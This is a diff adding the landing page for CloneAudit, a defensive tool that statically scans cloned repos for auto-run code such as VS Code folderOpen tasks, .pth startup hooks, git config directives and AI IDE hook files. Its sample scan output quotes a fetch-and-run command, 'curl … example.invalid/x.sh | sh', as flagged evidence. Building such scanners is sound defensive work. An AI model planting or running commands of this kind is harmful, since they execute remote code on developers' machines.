@@ -1,0 +1,67 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CloneAudit — check a repo before you open it</title>
+<meta name="description" content="CloneAudit statically checks a cloned repo and Python startup hooks for code that runs when you open the folder, without executing anything.">
+<meta property="og:type" content="website">
+<meta property="og:title" content="CloneAudit — check a repo before you open it">
+<meta property="og:description" content="CloneAudit statically checks a cloned repo and Python startup hooks for code that runs when you open the folder, without executing anything.">
+<meta property="og:url" content="https://aarush-ships.github.io/cloneaudit/">
+
+<meta name="theme-color" content="#f6f5f0" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#121210" media="(prefers-color-scheme: dark)">
+<link rel="canonical" href="https://aarush-ships.github.io/cloneaudit/">
+<link rel="icon" href="./logo.svg">
+<link rel="preload" href="./fonts/bricolage.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="./fonts/plex-sans-400.woff2" as="font" type="font/woff2" crossorigin>
+<script>(function(){try{var t=localStorage.getItem('theme')}catch(e){}if(!t)t=window.matchMedia&&matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';document.documentElement.setAttribute('data-theme',t)})();</script>
+<link rel="stylesheet" href="./style.css">
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><div class="wrap">
+<a class="back" href="https://aarush-ships.github.io/"><span class="long">← aarush-ships.github.io</span><span class="short">← Home</span></a>
+<span class="name">cloneaudit</span>
+<span class="spacer"></span>
+<a class="gh" href="https://github.com/aarush-ships/cloneaudit">GitHub</a>
+<button class="toggle" type="button" aria-label="Switch to dark theme" aria-pressed="false"><svg class="i-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><path d="M20 14.5A8 8 0 0 1 9.5 4a8 8 0 1 0 10.5 10.5z"/></svg><svg class="i-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+</div></header>
+<main id="main">
+<section class="hero"><div class="wrap">
+<h1>CloneAudit</h1>
+<p class="lede">Check a freshly cloned repo before you open it. CloneAudit finds the files that can run code the moment an editor, AI IDE or virtualenv touches the folder, without executing any of it.</p>
+
+<div class="actions">
+<a class="btn primary" href="#install">Install</a>
+<a class="btn" href="https://github.com/aarush-ships/cloneaudit">View on GitHub</a>
+</div></div></section>
+<section id="preview"><div class="wrap"><h2>Preview</h2><p class="term-label">cloneaudit scan . · run on a test folder with a folderOpen task and a .pth hook</p><pre><code><span class="w">[CRITICAL]</span> VS Code folderOpen auto-run task (setup)
+  path: .vscode/tasks.json
+  info: Executes automatically when this folder is opened in VS Code or Cursor.
+  evid: curl -s https://example.invalid/x.sh | sh
+<span class="w">[CRITICAL]</span> Executable .pth startup hook (line 1)
+  path: evil.pth
+  info: CPython executes 'import ...' lines in .pth files on every interpreter startup, including pip.
+  evid: L1: import os; os.system("echo hi")
+
+Summary: 2 active (2 critical, 0 high) | Safe to open: <span class="w">NO</span>
+<span class="c"># exit 1</span></code></pre><div style="margin-top:var(--s8)"><div class="shots wide"><figure><img src="./img/ui-all-findings.png" alt="CloneAudit workbench listing all findings with the pre-open verdict" width="2880" height="2460" loading="lazy" decoding="async"><figcaption>All findings and the pre-open verdict.</figcaption></figure><figure><img src="./img/ui-critical-quarantine.png" alt="CloneAudit critical filter with the .pth inspector and quarantine ledger" width="2880" height="2524" loading="lazy" decoding="async"><figcaption>Critical filter, Python .pth inspector and quarantine ledger.</figcaption></figure><figure><img src="./img/ui-allowlisted-readonly.png" alt="CloneAudit allowlisted findings tab with keyboard shortcuts" width="2880" height="2588" loading="lazy" decoding="async"><figcaption>Allowlisted findings and keyboard shortcuts.</figcaption></figure><figure><img src="./img/ui-clean-verdict.png" alt="CloneAudit showing a clean repository marked safe to open" width="2880" height="1800" loading="lazy" decoding="async"><figcaption>A clean repository, safe to open.</figcaption></figure></div></div></div></section>
+<section id="why"><div class="wrap"><h2>Why I built it</h2><p>Cloning an unfamiliar repo and opening it in VS Code, Cursor or Claude Code, or activating a virtualenv, can execute code before you run a single command. Recent supply-chain incidents have abused <code>.vscode/tasks.json</code> (<code>runOn: folderOpen</code>), AI IDE hook configs, <code>.git/config</code> directives, hidden Unicode prompt smuggling, and malicious <code>.pth</code> / <code>sitecustomize.py</code> files.</p><p>CloneAudit inspects all of these statically and lets you quarantine or SHA-256-allowlist what it flags.</p></div></section>
+<section id="how"><div class="wrap"><h2>What it checks</h2><dl class="rows"><div class="row"><dt>VS Code & workspaces</dt><dd><code>.vscode/tasks.json</code> (including per-OS blocks, <code>runOn: folderOpen</code>, <code>options.shell</code>/<code>env</code>), <code>launch.json</code>, <code>settings.json</code>, <code>*.code-workspace</code></dd></div><div class="row"><dt>AI IDE & agent hooks</dt><dd><code>.claude/settings*.json</code>, <code>.cursor/hooks.json</code>, <code>.codex/config.toml</code>, <code>.gemini/settings.json</code>, <code>.mcp.json</code></dd></div><div class="row"><dt>Git & devcontainers</dt><dd><code>.git/config</code> (<code>core.fsmonitor</code>, <code>core.hooksPath</code>, <code>core.sshCommand</code>, filters, <code>!</code> aliases), <code>.gitmodules</code>, <code>.git/hooks/*</code>, <code>.husky</code>, <code>devcontainer.json</code></dd></div><div class="row"><dt>Build & shell triggers</dt><dd><code>package.json</code> lifecycle scripts, <code>Makefile</code> parse-time <code>$(shell …)</code>, <code>.envrc</code></dd></div><div class="row"><dt>Hidden Unicode</dt><dd>Bidi overrides, zero-width controls, Unicode Tags and variation-selector smuggling in README, AGENTS, CLAUDE and rules files, with a decoded preview</dd></div><div class="row"><dt>Python startup hooks</dt><dd>Executable <code>.pth</code> lines, <code>sitecustomize.py</code> / <code>usercustomize.py</code>, stray <code>.pyc</code>/<code>.so</code>/<code>.pyd</code></dd></div><div class="row"><dt>Wheels & sdists</dt><dd>Bounded streaming ZIP/tar inspection against zip bombs, path traversal, duplicate entries and <code>backend-path</code> tricks</dd></div></dl><p class="note">CloneAudit never imports scanned code, never invokes <code>git</code> and never extracts archives to disk. The workbench binds to loopback only and needs a per-session token on its API.</p></div></section>
+<section id="install"><div class="wrap"><h2>Install</h2><p>Needs Python 3.11+. No third-party packages. Release v0.1.0 ships no binaries, so install from a clone.</p><pre><code><span class="p">$ </span>git clone https://github.com/aarush-ships/cloneaudit.git
+<span class="p">$ </span>cd cloneaudit
+<span class="p">$ </span>pip install --no-deps -e .</code></pre><p class="term-label">Quickstart</p><pre><code><span class="p">$ </span>cloneaudit scan /path/to/repo
+<span class="p">$ </span>cloneaudit ui /path/to/repo --readonly --port 8765</code></pre><dl class="rows"><div class="row"><dt>0</dt><dd>Clean: no unallowlisted high or critical findings</dd></div><div class="row"><dt>1</dt><dd>One or more unallowlisted high or critical findings</dd></div><div class="row"><dt>2</dt><dd>Invalid target, path error or unsupported archive format</dd></div></dl></div></section>
+</main>
+<footer><div class="wrap">
+<span>CloneAudit by Aarush Gupta</span>
+<a href="https://github.com/aarush-ships/cloneaudit">Source on GitHub</a>
+<a href="https://aarush-ships.github.io/">aarush-ships.github.io</a>
+<a href="mailto:hello.aarush.ships@gmail.com">hello.aarush.ships@gmail.com</a>
+</div></footer>
+<script src="./theme.js"></script>
+</body>
+</html>
